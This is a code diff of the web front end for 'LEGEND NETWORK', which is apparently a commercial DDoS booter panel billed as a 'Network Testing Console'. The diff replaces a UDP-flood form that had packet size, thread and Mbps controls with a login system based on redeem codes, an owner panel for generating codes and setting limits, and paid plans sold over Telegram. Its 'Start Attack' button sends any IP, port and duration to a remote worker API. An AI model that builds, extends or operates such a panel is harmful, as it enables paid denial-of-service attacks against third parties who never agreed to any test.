@@ -7,260 +7,248 @@
 <style>
 *{box-sizing:border-box}
 body{margin:0;background:radial-gradient(ellipse at 80% 0,#35105b,transparent 55%),#090711;color:#f7efff;font:16px system-ui,sans-serif;min-height:100vh}
-header{text-align:center;padding:28px 20px}
-h1{font-size:clamp(28px,6vw,56px);font-style:italic;margin:0;letter-spacing:3px;background:linear-gradient(#fff,#b66cff);background-clip:text;color:transparent}
+header{text-align:center;padding:26px 20px}
+h1{font-size:clamp(26px,6vw,50px);font-style:italic;margin:0;letter-spacing:3px;background:linear-gradient(#fff,#b66cff);background-clip:text;color:transparent}
 header p{color:#c5a9df;margin:6px}
 .wrap{max-width:940px;margin:auto;padding:20px}
-.card{background:#100b1de8;border:1px solid #7936ad;border-radius:18px;box-shadow:0 0 24px #a020f022;padding:24px;margin-bottom:18px}
-label{display:block;margin:14px 0 7px;color:#dcb5ff;font-size:14px}
-input,select{width:100%;padding:14px;background:#0b0814;border:1px solid #663694;border-radius:10px;color:#fff;font:inherit}
-button{width:100%;margin-top:18px;padding:16px;border:1px solid #db9aff;border-radius:12px;background:linear-gradient(100deg,#a52aff,#49116e);color:#fff;font:bold 17px system-ui;box-shadow:0 0 22px #a52aff77;cursor:pointer}
-button:disabled{opacity:.5;cursor:not-allowed}
-button.ghost{background:#150d24;box-shadow:none;border-color:#4a2368;color:#c9aee3}
-button.danger{background:linear-gradient(100deg,#c22b3d,#5c1020);border-color:#ff8b9b;box-shadow:0 0 18px #c22b3d55}
-button.mini{width:auto;margin:0;padding:6px 12px;font-size:13px;border-radius:9px;box-shadow:none}
+.card{background:#100b1de8;border:1px solid #7936ad;border-radius:18px;box-shadow:0 0 24px #a020f022;padding:22px;margin-bottom:18px}
+label{display:block;margin:12px 0 6px;color:#dcb5ff;font-size:14px}
+input{width:100%;padding:14px;background:#0b0814;border:1px solid #663694;border-radius:10px;color:#fff;font:inherit}
+button{width:100%;margin-top:14px;padding:15px;border:1px solid #db9aff;border-radius:12px;background:linear-gradient(100deg,#a52aff,#49116e);color:#fff;font:bold 16px system-ui;cursor:pointer}
+button.ghost{background:#150d24;border-color:#4a2368;color:#c9aee3}
+button.danger{background:linear-gradient(100deg,#c22b3d,#5c1020);border-color:#ff8b9b}
+button.mini{width:auto;margin:0;padding:6px 12px;font-size:13px;border-radius:9px}
 .fields{display:grid;grid-template-columns:1fr 1fr;gap:12px}
-.fields4{display:grid;grid-template-columns:repeat(4,1fr);gap:12px}
-.stats{display:grid;grid-template-columns:repeat(4,1fr);gap:10px;margin-top:16px}
-.stat{background:#100b1d;border:1px solid #4a2368;border-radius:14px;padding:14px;text-align:center;color:#dcb5ff;font-size:12px}
-.stat b{display:block;font-size:19px;color:#fff;margin-top:5px}
+.stats{display:grid;grid-template-columns:repeat(3,1fr);gap:10px;margin-top:14px}
+.stat{background:#100b1d;border:1px solid #4a2368;border-radius:14px;padding:12px;text-align:center;color:#dcb5ff;font-size:12px}
+.stat b{display:block;font-size:18px;color:#fff;margin-top:4px}
 small,.muted{color:#a891bd}
-.ok{color:#5ef08a}.bad{color:#ff6b6b}.warn{color:#ffc857}
-table{width:100%;border-collapse:collapse;font-size:13px;margin-top:12px}
-th,td{text-align:left;padding:9px;border-bottom:1px solid #26163a}
-th{color:#c9aee3;font-weight:600}
+.ok{color:#5ef08a}.bad{color:#ff6b6b}
+table{width:100%;border-collapse:collapse;font-size:13px;margin-top:10px}
+th,td{text-align:left;padding:8px;border-bottom:1px solid #26163a}
+th{color:#c9aee3}
 [hidden]{display:none!important}
-.chip{display:inline-block;border:1px solid #7936ad;border-radius:8px;padding:3px 9px;margin:3px;font-size:13px;color:#dcb5ff}
-.bar{height:8px;background:#1c1030;border-radius:99px;overflow:hidden;margin-top:8px}
-.bar>i{display:block;height:100%;background:linear-gradient(90deg,#a52aff,#5ef08a)}
-.row{display:flex;justify-content:space-between;padding:10px 0}
-footer{text-align:center;padding:24px;color:#7d6b91;font-size:13px}
-@media(max-width:650px){.fields,.fields4,.stats{grid-template-columns:1fr 1fr}}
+.plan{display:flex;justify-content:space-between;align-items:center;gap:10px;background:#120c20;border:1px solid #4a2368;border-radius:12px;padding:12px;margin-bottom:10px}
+.plan b{font-size:18px}
+.plan button{width:auto;margin:0;padding:9px 16px;font-size:13px}
+footer{text-align:center;padding:22px;color:#7d6b91;font-size:13px}
+@media(max-width:650px){.fields,.stats{grid-template-columns:1fr 1fr}}
 </style>
 </head>
 <body>
-<header><div style="font-size:32px;color:#d9a2ff">♛</div><h1>LEGEND NETWORK</h1><p>Network Testing Console</p></header>
-
+<header><div style="font-size:30px;color:#d9a2ff">♛</div><h1>LEGEND NETWORK</h1><p>Network Testing Console</p></header>
 <div class="wrap">
 
-  <div class="card">
-    <h2 style="margin-top:0">🔗 API Connection</h2>
-    <small>Worker URL + API key. Browser me save rehti hai.</small>
-    <label for="apiIn">API URL</label>
-    <input id="apiIn" placeholder="https://udpapi.xxxx.workers.dev" autocomplete="off">
-    <label for="keyIn">API Key</label>
-    <input id="keyIn" placeholder="48-char key" autocomplete="off" type="password">
-    <label for="routeIn">Route</label>
-    <select id="routeIn">
-      <option value="direct">Direct (worker CORS chahiye)</option>
-      <option value="corsproxy">corsproxy.io (proxy)</option>
-      <option value="allorigins">allorigins (proxy)</option>
-    </select>
-    <div class="fields">
-      <button id="connectBtn">Connect</button>
-      <button id="discBtn" class="ghost">Disconnect</button>
-    </div>
-    <p id="cfgMsg" role="status"></p>
+  <div class="card" id="loginCard">
+    <h2 style="margin-top:0">🔐 Access</h2>
+    <small>User apna redeem code daale, owner apni owner key.</small>
+    <label for="keyIn">Access key</label>
+    <input id="keyIn" type="password" placeholder="LG-XXXX ya owner key" autocomplete="off">
+    <button id="loginBtn">Login</button>
+    <p id="loginMsg" role="status"></p>
   </div>
 
-  <div id="appView" hidden>
-
+  <div id="app" hidden>
     <div class="card">
-      <h2 style="margin-top:0">⚡ Launch Test</h2>
-      <small id="statusLine">syncing…</small>
-      <form id="atkForm">
-        <div class="fields">
-          <div><label for="ip">IP / Host</label><input id="ip" placeholder="52.1.2.3" required></div>
-          <div><label for="port">Port</label><input id="port" type="number" min="1" max="65535" value="80" required></div>
-        </div>
-        <div class="fields4">
-          <div><label for="dur">Duration (s)</label><input id="dur" type="number" min="1" max="240" value="30" required></div>
-          <div><label for="pkt">Packet (B)</label><input id="pkt" type="number" min="8" max="1472" value="1400" required></div>
-          <div><label for="thr">Threads</label><input id="thr" type="number" min="1" max="2" value="2" required></div>
-          <div><label for="mbps">Mbps</label><input id="mbps" type="number" min="1" max="300" value="100" required></div>
-        </div>
-        <p class="muted" style="margin:12px 0 0">Estimated spend: <b id="estMb">—</b> MB</p>
-        <button id="atkBtn">⚡ Start Attack</button>
-      </form>
-      <p id="atkMsg" role="status"></p>
-      <div style="margin-top:12px"><small>Often blocked ports:</small>
-        <div><span class="chip">22</span><span class="chip">25</span><span class="chip">123</span><span class="chip">161</span><span class="chip">3389</span></div>
+      <div style="display:flex;justify-content:space-between;align-items:center">
+        <h2 style="margin:0" id="roleTitle">⚡ Launch</h2>
+        <button class="mini ghost" id="logoutBtn">Logout</button>
       </div>
+      <small id="statusLine">syncing…</small>
+      <div class="fields">
+        <div><label for="ip">IP</label><input id="ip" placeholder="52.1.2.3"></div>
+        <div><label for="port">Port</label><input id="port" type="number" value="80" min="1" max="65535"></div>
+      </div>
+      <label for="dur">Duration (s)</label>
+      <input id="dur" type="number" value="30" min="1">
+      <button id="atkBtn">⚡ Start Attack</button>
+      <p id="atkMsg" role="status"></p>
       <div class="stats">
-        <div class="stat">Engine<b id="sOnline">—</b></div>
-        <div class="stat">Slots free<b id="sSlots">—</b></div>
-        <div class="stat">Free Mbps<b id="sFree">—</b></div>
         <div class="stat">Running<b id="sRun">—</b></div>
+        <div class="stat">Free slots<b id="sSlots">—</b></div>
+        <div class="stat">Max time<b id="sMax">—</b></div>
       </div>
     </div>
 
     <div class="card">
       <h2 style="margin-top:0">▤ Jobs</h2>
-      <table>
-        <thead><tr><th>Job</th><th>Target</th><th>Dur</th><th>Mbps</th><th>Sent</th><th>State</th><th></th></tr></thead>
-        <tbody id="jobBody"><tr><td colspan="7" class="muted">No jobs</td></tr></tbody>
-      </table>
-      <button id="stopAllBtn" class="danger">■ Stop All My Jobs</button>
+      <table><thead><tr><th>Target</th><th>Dur</th><th>Left</th><th></th></tr></thead>
+      <tbody id="jobBody"><tr><td colspan="4" class="muted">No jobs</td></tr></tbody></table>
+      <button class="danger" id="stopAllBtn">■ Stop all my jobs</button>
       <p id="jobMsg" role="status"></p>
     </div>
 
-    <div class="card">
-      <h2 style="margin-top:0">📊 Usage</h2>
-      <div class="row"><span>Today</span><b id="uDay">—</b></div>
-      <div class="bar"><i id="uDayBar" style="width:0%"></i></div>
-      <div class="row" style="padding-top:14px"><span>This month</span><b id="uMon">—</b></div>
-      <div class="bar"><i id="uMonBar" style="width:0%"></i></div>
-      <div class="row" style="padding-top:14px"><span>Key quota</span><b id="uQuota">—</b></div>
+    <div class="card" id="ownerCard" hidden>
+      <h2 style="margin-top:0">🎟️ Codes (owner)</h2>
+      <div class="fields">
+        <div><label for="genDays">Days</label><input id="genDays" type="number" value="1" min="1"></div>
+        <div><label for="genUses">Max uses</label><input id="genUses" type="number" value="1" min="1"></div>
+      </div>
+      <button id="genBtn">Generate code</button>
+      <p id="genMsg" role="status"></p>
+      <table><thead><tr><th>Code</th><th>Left</th><th>Used</th><th></th></tr></thead>
+      <tbody id="codeBody"><tr><td colspan="4" class="muted">—</td></tr></tbody></table>
     </div>
 
+    <div class="card" id="ownerSet" hidden>
+      <h2 style="margin-top:0">⚙️ Settings</h2>
+      <div class="fields">
+        <div><label for="setTime">Max time (s)</label><input id="setTime" type="number" min="1"></div>
+        <div><label for="setConc">Max concurrent</label><input id="setConc" type="number" min="1"></div>
+      </div>
+      <button id="setBtn">Save</button>
+      <p id="setMsg" role="status"></p>
+    </div>
+
+    <div class="card">
+      <h2 style="margin-top:0">💰 Plans</h2>
+      <small>Plan par tap karo — Telegram par admin ko message ban jayega.</small>
+      <div id="plans" style="margin-top:12px"></div>
+    </div>
   </div>
 </div>
-
-<footer>LEGEND NETWORK · Engine v3</footer>
+<footer>LEGEND NETWORK · Engine v4</footer>
 
 <script>
+const API = "https://soul-api.kumarankush71178.workers.dev";
 const $ = id => document.getElementById(id);
-let API = localStorage.getItem('lg_api') || '';
-let KEY = localStorage.getItem('lg_key') || '';
-let ROUTE = localStorage.getItem('lg_route') || 'corsproxy';
-let POLL = null;
+let KEY = localStorage.getItem("lg_key") || "";
+let SECRET = localStorage.getItem("lg_secret") || "";
+let ROLE = "", CFG = {prices:[], admin_username:"", max_time:240, max_concurrent:2}, POLL = null;
 
-$('apiIn').value = API;
-$('keyIn').value = KEY;
-$('routeIn').value = ROUTE;
+const say=(el,t,c)=>{const n=$(el);n.className=c||"";n.textContent=t;};
+const secH = () => SECRET ? {"x-admin-secret":SECRET} : {};
 
-const say = (el, txt, cls) => { const n = $(el); n.className = cls || ''; n.textContent = txt; };
-const mb = v => (v >= 1024 ? (v / 1024).toFixed(2) + ' GB' : (v || 0).toFixed(1) + ' MB');
-const base = () => API.replace(/\/+$/, '');
-
-function buildUrl(path) {
-  const full = base() + path;
-  if (ROUTE === 'corsproxy') return 'https://corsproxy.io/?url=' + encodeURIComponent(full);
-  if (ROUTE === 'allorigins') return 'https://api.allorigins.win/raw?url=' + encodeURIComponent(full);
-  return full;
+async function call(path, opts={}){
+  try{
+    const r = await fetch(API+path, {...opts,
+      headers:{"content-type":"application/json","x-api-key":KEY, ...(opts.headers||{})}});
+    const body = await r.json().catch(()=>({}));
+    return {code:r.status, body};
+  }catch(e){ return {code:0, body:{error:"network error"}}; }
 }
 
-async function call(path, opts = {}) {
-  try {
-    const r = await fetch(buildUrl(path), {
-      ...opts,
-      headers: { 'X-API-Key': KEY, 'content-type': 'application/json', ...(opts.headers || {}) },
-    });
-    const body = await r.json().catch(() => ({}));
-    if (r.status === 401 && body.error && body.error !== 'missing api key') {
-      say('cfgMsg', 'Key rejected — dobara connect kar', 'bad');
-    }
-    return { code: r.status, body };
-  } catch (e) {
-    return { code: 0, body: { error: 'blocked: ' + e.message + ' — route badal' } };
-  }
-}
-
-function connected() {
-  $('appView').hidden = false;
-  say('cfgMsg', 'connected via ' + ROUTE, 'ok');
-  clearInterval(POLL);
-  poll();
-  POLL = setInterval(poll, 4000);
-}
-
-$('connectBtn').onclick = async () => {
-  API = $('apiIn').value.trim();
-  KEY = $('keyIn').value.trim();
-  ROUTE = $('routeIn').value;
-  if (!/^https:\/\/.+/.test(API)) return say('cfgMsg', 'URL https:// se shuru hona chahiye', 'bad');
-  if (!KEY) return say('cfgMsg', 'API key chahiye', 'bad');
-  localStorage.setItem('lg_api', API);
-  localStorage.setItem('lg_key', KEY);
-  localStorage.setItem('lg_route', ROUTE);
-  say('cfgMsg', 'checking…', 'muted');
-  const { code, body } = await call('/health');
-  if (code === 200 && body.ok) return connected();
-  say('cfgMsg', (body.error || 'connect failed (' + code + ')') + ' — dusra route try kar', 'bad');
-};
-
-$('discBtn').onclick = () => {
-  clearInterval(POLL); POLL = null;
-  $('appView').hidden = true;
-  say('cfgMsg', 'disconnected', 'muted');
-};
-
-async function poll() {
-  const h = await call('/health');
-  const on = h.code === 200 && h.body.ok;
-  $('sOnline').textContent = on ? 'ONLINE' : 'OFFLINE';
-  $('sOnline').className = on ? 'ok' : 'bad';
-
-  const { code, body } = await call('/status');
-  if (code !== 200) { $('statusLine').textContent = body.error || 'status failed'; return; }
-
-  const jobs = body.jobs || {};
-  $('sRun').textContent = (Object.values(jobs).filter(j => !j.done)).length;
-  $('sFree').textContent = body.free_mbps ?? '—';
-  $('sSlots').textContent = Math.max(0, (body.max_slots || 0) - (body.active || 0));
-  $('statusLine').textContent = on
-    ? `Engine live · max ${body.max_slots} parallel · 240s max`
-    : 'Engine offline — VPS check karo';
-
-  $('uDay').textContent = mb(body.day_used_mb) + ' / ' + mb(body.day_budget_mb);
-  $('uDayBar').style.width = Math.min(100, (body.day_used_mb / (body.day_budget_mb || 1)) * 100) + '%';
-  $('uMon').textContent = mb(body.month_used_mb) + ' / ' + mb(body.month_budget_mb);
-  $('uMonBar').style.width = Math.min(100, (body.month_used_mb / (body.month_budget_mb || 1)) * 100) + '%';
-
-  const list = Object.values(jobs).sort((a, b) => b.started - a.started).slice(0, 25);
-  $('jobBody').innerHTML = list.map(j => {
-    const left = Math.max(0, Math.round(j.duration - (Date.now() / 1000 - j.started)));
-    const st = j.done ? '<span class="muted">done</span>'
-      : j.stopped ? '<span class="warn">stopped</span>'
-      : `<span class="ok">${left}s left</span>`;
-    return `<tr><td>${j.id}</td><td>${j.target}:${j.port}</td><td>${j.duration}s</td>
-      <td>${j.mbps}</td><td>${mb(j.sent_mb)}</td><td>${st}</td>
-      <td>${j.done ? '' : `<button class="mini danger" data-stop="${j.id}">■</button>`}</td></tr>`;
-  }).join('') || '<tr><td colspan="7" class="muted">No jobs</td></tr>';
-
-  document.querySelectorAll('[data-stop]').forEach(b => b.onclick = async () => {
-    const r = await call('/stop/' + b.dataset.stop, { method: 'POST' });
-    say('jobMsg', r.code === 200 ? 'stopped ' + b.dataset.stop : (r.body.error || 'failed'),
-        r.code === 200 ? 'ok' : 'bad');
-    poll();
+async function loadConfig(){
+  try{ const r = await fetch(API+"/api/config"); if(r.ok) CFG = await r.json(); }catch(e){}
+  $("sMax").textContent = CFG.max_time+"s";
+  $("dur").max = CFG.max_time;
+  $("dur").value = Math.min(30, CFG.max_time);
+  $("plans").innerHTML = (CFG.prices||[]).map((p,i)=>
+    `<div class="plan"><div><b>${p.label}</b><br><small>${p.price} 💵</small></div>
+     <button data-buy="${i}">Buy</button></div>`).join("");
+  document.querySelectorAll("[data-buy]").forEach(b=>{
+    b.onclick = ()=>{
+      const p = CFG.prices[+b.dataset.buy];
+      const txt = encodeURIComponent(`Hi, mujhe plan chahiye: ${p.label} (${p.price})`);
+      window.open(`https://t.me/${CFG.admin_username}?text=${txt}`,"_blank");
+    };
   });
-
-  const u = await call('/usage');
-  if (u.code === 200) $('uQuota').textContent = mb(u.body.used_mb) + ' / ' + mb(u.body.quota_mb);
 }
 
-function updEst() {
-  $('estMb').textContent = (((+$('mbps').value || 0) * (+$('dur').value || 0)) / 8).toFixed(1);
-}
-['mbps', 'dur'].forEach(id => $(id).oninput = updEst);
-updEst();
-
-$('atkForm').onsubmit = async e => {
-  e.preventDefault();
-  const payload = {
-    target: $('ip').value.trim(), port: +$('port').value, duration: +$('dur').value,
-    pkt_size: +$('pkt').value, threads: +$('thr').value, mbps: +$('mbps').value,
-  };
-  $('atkBtn').disabled = true;
-  const { code, body } = await call('/attack', { method: 'POST', body: JSON.stringify(payload) });
-  $('atkBtn').disabled = false;
-  if (code === 202) {
-    say('atkMsg', `✅ ${body.job_id} started · ~${body.estimated_mb} MB · ${body.slots_left} slots left`, 'ok');
-    poll();
-  } else {
-    say('atkMsg', (body.error || 'failed') +
-      (body.free_mbps !== undefined ? ` (free ${body.free_mbps} mbps)` : ''), 'bad');
+async function doLogin(){
+  KEY = $("keyIn").value.trim();
+  if(!KEY) return say("loginMsg","key daalo","bad");
+  say("loginMsg","checking…","muted");
+  const r = await call("/api/login",{method:"POST", body:JSON.stringify({key:KEY})});
+  if(r.code !== 200) return say("loginMsg", r.body.error||"login failed","bad");
+  ROLE = r.body.role;
+  localStorage.setItem("lg_key",KEY);
+  if(ROLE === "owner" && !SECRET){
+    const s = prompt("Owner admin secret:");
+    if(s){ SECRET = s.trim(); localStorage.setItem("lg_secret",SECRET); }
   }
+  enterApp();
+}
+
+function enterApp(){
+  $("loginCard").hidden = true;
+  $("app").hidden = false;
+  $("roleTitle").textContent = ROLE === "owner" ? "⚡ Owner Console" : "⚡ Launch Attack";
+  $("ownerCard").hidden = ROLE !== "owner";
+  $("ownerSet").hidden = ROLE !== "owner";
+  clearInterval(POLL); poll(); POLL = setInterval(poll,3000);
+}
+
+function logout(){
+  clearInterval(POLL); localStorage.removeItem("lg_key");
+  KEY=""; ROLE=""; $("app").hidden=true; $("loginCard").hidden=false;
+  say("loginMsg","logged out","muted");
+}
+
+async function poll(){
+  const r = await call("/api/status");
+  if(r.code === 401){ logout(); return; }
+  if(r.code !== 200) return say("statusLine", r.body.error||"status error","bad");
+  const items = r.body.items||[];
+  $("sRun").textContent = items.length;
+  $("sSlots").textContent = Math.max(0,(r.body.max_concurrent||0)-items.length);
+  $("sMax").textContent = (r.body.max_time||0)+"s";
+  $("statusLine").textContent = "engine live · "+items.length+"/"+r.body.max_concurrent+" slots";
+  $("jobBody").innerHTML = items.map(j=>{
+    const left = Math.max(0, Math.round((j.created + j.time*1000 - Date.now())/1000));
+    return `<tr><td>${j.ip}:${j.port}</td><td>${j.time}s</td><td class="ok">${left}s</td>
+      <td><button class="mini danger" data-stop="${j.id}">■</button></td></tr>`;
+  }).join("") || `<tr><td colspan="4" class="muted">No jobs</td></tr>`;
+  document.querySelectorAll("[data-stop]").forEach(b=>{
+    b.onclick = async ()=>{ await call("/api/stop",{method:"POST",body:JSON.stringify({id:b.dataset.stop})}); poll(); };
+  });
+  if(ROLE === "owner"){
+    const s = await call("/api/admin/settings");
+    if(s.code === 200){ $("setTime").value = s.body.max_time; $("setConc").value = s.body.max_concurrent; }
+    loadCodes();
+  }
+}
+
+async function loadCodes(){
+  const r = await call("/api/admin/codes",{headers:secH()});
+  if(r.code !== 200) return;
+  $("codeBody").innerHTML = (r.body.items||[]).map(c=>{
+    const h = Math.max(0, Math.round((c.expires_at-Date.now())/3600000));
+    return `<tr><td><code>${c.code}</code></td><td>${h}h</td><td>${c.redeem_count}/${c.max_uses}</td>
+      <td><button class="mini danger" data-del="${c.code}">✕</button></td></tr>`;
+  }).join("") || `<tr><td colspan="4" class="muted">—</td></tr>`;
+  document.querySelectorAll("[data-del]").forEach(b=>{
+    b.onclick = async ()=>{ await call("/api/admin/code?code="+encodeURIComponent(b.dataset.del),{method:"DELETE",headers:secH()}); loadCodes(); };
+  });
+}
+
+$("loginBtn").onclick = doLogin;
+$("keyIn").onkeydown = e => { if(e.key === "Enter") doLogin(); };
+$("logoutBtn").onclick = logout;
+
+$("atkBtn").onclick = async ()=>{
+  const body = {ip:$("ip").value.trim(), port:+$("port").value, time:+$("dur").value};
+  const r = await call("/api/attack",{method:"POST", body:JSON.stringify(body)});
+  say("atkMsg", r.code===202 ? "✅ started" : (r.body.error||"failed"), r.code===202?"ok":"bad");
+  if(r.code===202) poll();
 };
 
-$('stopAllBtn').onclick = async () => {
-  const r = await call('/stop', { method: 'POST' });
-  say('jobMsg', r.code === 200 ? `stopped ${r.body.count} job(s)` : (r.body.error || 'failed'),
-      r.code === 200 ? 'ok' : 'bad');
+$("stopAllBtn").onclick = async ()=>{
+  const r = await call("/api/stopall",{method:"POST", body:"{}"});
+  say("jobMsg", r.code===200 ? "stopped" : (r.body.error||"failed"), r.code===200?"ok":"bad");
   poll();
 };
 
-if (API && KEY) call('/health').then(r => { if (r.code === 200 && r.body.ok) connected(); });
+$("genBtn").onclick = async ()=>{
+  const r = await call("/api/admin/gen",{method:"POST", headers:secH(),
+    body:JSON.stringify({days:+$("genDays").value, uses:+$("genUses").value})});
+  say("genMsg", r.code===200 ? "✅ "+r.body.code : (r.body.error||"failed"), r.code===200?"ok":"bad");
+  if(r.code===200) loadCodes();
+};
+
+$("setBtn").onclick = async ()=>{
+  const r = await call("/api/admin/settings",{method:"POST", headers:secH(),
+    body:JSON.stringify({max_time:+$("setTime").value, max_concurrent:+$("setConc").value})});
+  say("setMsg", r.code===200 ? "✅ saved" : (r.body.error||"failed"), r.code===200?"ok":"bad");
+};
+
+(async ()=>{
+  await loadConfig();
+  if(KEY){
+    const r = await call("/api/login",{method:"POST", body:JSON.stringify({key:KEY})});
+    if(r.code===200){ ROLE=r.body.role; enterApp(); }
+  }
+})();
 </script>
 </body>
 </html>
